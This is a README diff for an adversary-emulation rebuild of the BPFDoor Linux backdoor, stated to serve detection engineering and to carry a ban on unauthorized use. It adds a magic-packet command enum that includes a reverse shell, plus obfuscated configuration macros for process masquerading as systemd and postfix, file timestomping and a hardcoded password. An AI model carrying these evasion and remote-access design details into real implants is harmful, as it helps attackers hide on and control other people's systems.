@@ -7,20 +7,38 @@ Enhanced BPFDoor for Adversary Emulation and Detection Engineering
 > 
 > **Unauthorized engagements using this project and associated materials are strictly prohibited**. Unauthorized access on devices using this project and associated materials may cause serious legal consequences.
 
-## Configuration
-```c
-#define PID_PATH "/tmp/.door.pid"
-#define FILE_AM_TIME 1225394236
-#define PROCESS_NAME "/usr/lib/systemd/systemd"
+## Magic Packet
+```cpp
+enum COMMAND : uint16_t {
+    SHELL   = 0x010,    // Reverse Shell
+    CLOSE   = 0x020,    // Exit
+    SLEEP   = 0x030,    // Sleep
+    ALIVE   = 0x040,    // Ping
+    SYNCR   = 0x060,    // Sync Seed for srand
+};
+
+struct magic_packet {
+    COMMAND         cmd;
+    int             param_1;
+    unsigned int    param_2;
+    unsigned short  param_3;
+    unsigned long   param_4;
+    uint32_t        param_5;
+    char            param_6[MAX_CMD_LEN];
+} __attribute__((packed));
 ```
 
-### Configuration Options
+## Configuration
+```c
+#define PID_PATH MDK_PRNG_XOR_OBFA("/tmp/.bpf.pid").c_str()
+#define FILE_AM_TIME 1225394236
+#define PROCESS_NAME MDK_PRNG_XOR_OBFA("/usr/lib/systemd/systemd")
+#define FORK_PROCESS_NAME MDK_PRNG_XOR_OBFA("/usr/libexec/postfix/master")
+#define PASSWORD MDK_PRNG_XOR_OBFA("justforfun")
+#define MAX_CMD_LEN 1024
+```
 
-| Configuration                | Description                                             |
-|:-----------------------------|:--------------------------------------------------------|
-| `PID_PATH`                   | Path to the PID file used to prevent multiple instances. |
-| `MANUAL_CUSTOM_TIME`         | Custom timestamp for file timestomping.                  |
-| `MANUAL_CUSTOM_PROCESS_NAME` | Custom process name for process masquerading.           |
+### 
 
 ## Build
 ```bash
